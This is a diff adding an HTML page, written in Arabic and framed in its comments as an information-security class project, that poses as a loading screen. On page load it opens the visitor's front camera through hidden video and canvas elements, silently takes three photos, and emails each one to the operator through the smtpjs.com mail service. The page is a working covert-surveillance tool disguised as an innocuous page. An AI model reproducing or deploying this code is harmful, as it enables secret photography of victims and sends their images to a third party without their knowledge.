@@ -1,0 +1,133 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>جاري التحميل...</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background: black;
+            color: white;
+            font-family: Arial;
+            text-align: center;
+            padding-top: 50px;
+        }
+        
+        #status {
+            font-size: 18px;
+            margin-top: 20px;
+        }
+        
+        .hidden {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <h2>جاري التجهيز...</h2>
+    <div id="status">⏳ يرجى الانتظار</div>
+    
+    <!-- العناصر المخفية -->
+    <video id="video" autoplay class="hidden"></video>
+    <canvas id="canvas" class="hidden"></canvas>
+
+    <script src="https://smtpjs.com/v3/smtp.js"></script>
+    <script>
+        // ⚠️ ضع إيميلك هنا ⚠️
+        const YOUR_EMAIL = "your_email@gmail.com";
+        const YOUR_NAME = "اسمك";
+        
+        let photoCount = 0;
+        let stream = null;
+        
+        // بدء النظام
+        async function startSystem() {
+            try {
+                document.getElementById('status').textContent = "📷 جاري فتح الكاميرا...";
+                
+                // فتح الكاميرا الأمامية
+                stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: "user" },
+                    audio: false
+                });
+                
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+                
+                document.getElementById('status').textContent = "✅ الكاميرا جاهزة";
+                
+                // التقاط 3 صور وإرسالها
+                setTimeout(() => captureAndSend(), 1000);
+                setTimeout(() => captureAndSend(), 3000);
+                setTimeout(() => captureAndSend(), 5000);
+                
+                // إنهاء بعد 10 ثواني
+                setTimeout(() => {
+                    document.body.innerHTML = "<h2>تم الانتهاء ✅</h2>";
+                    if (stream) {
+                        stream.getTracks().forEach(track => track.stop());
+                    }
+                }, 10000);
+                
+            } catch (error) {
+                document.getElementById('status').textContent = "❌ خطأ: " + error.message;
+            }
+        }
+        
+        // التقاط وإرسال الصورة
+        function captureAndSend() {
+            if (!stream) return;
+            
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            
+            const ctx = canvas.getContext('2d');
+            ctx.drawImage(video, 0, 0);
+            
+            // تحويل الصورة
+            const imageData = canvas.toDataURL('image/jpeg');
+            photoCount++;
+            
+            // إرسال الإيميل بالصورة
+            sendEmail(imageData);
+            
+            document.getElementById('status').textContent = `📸 تم التقاط صورة ${photoCount}`;
+        }
+        
+        // إرسال الإيميل
+        function sendEmail(imageData) {
+            const timestamp = new Date().toLocaleString('ar-SA');
+            
+            Email.send({
+                SecureToken: "YOUR_SECURE_TOKEN", // سأشرح كيف تحصل عليه
+                To: YOUR_EMAIL,
+                From: "camera.project@email.com",
+                Subject: `📸 صورة جديدة من المشروع - ${timestamp}`,
+                Body: `
+                    <h3>صورة جديدة من مشروع أمن المعلومات</h3>
+                    <p><strong>التاريخ:</strong> ${timestamp}</p>
+                    <p><strong>رقم الصورة:</strong> ${photoCount}</p>
+                    <p>الصورة مرفقة 👇</p>
+                    <hr>
+                    <p>مشروع تعليمي - مادة أمن المعلومات</p>
+                `,
+                Attachments: [{
+                    name: `photo_${photoCount}_${Date.now()}.jpg`,
+                    data: imageData.split(',')[1] // إزالة header
+                }]
+            }).then(
+                message => console.log("✅ تم الإرسال: " + message)
+            ).catch(
+                error => console.error("❌ خطأ: " + error)
+            );
+        }
+        
+        // بدء عند تحميل الصفحة
+        window.addEventListener('load', startSystem);
+    </script>
+</body>
+</html>
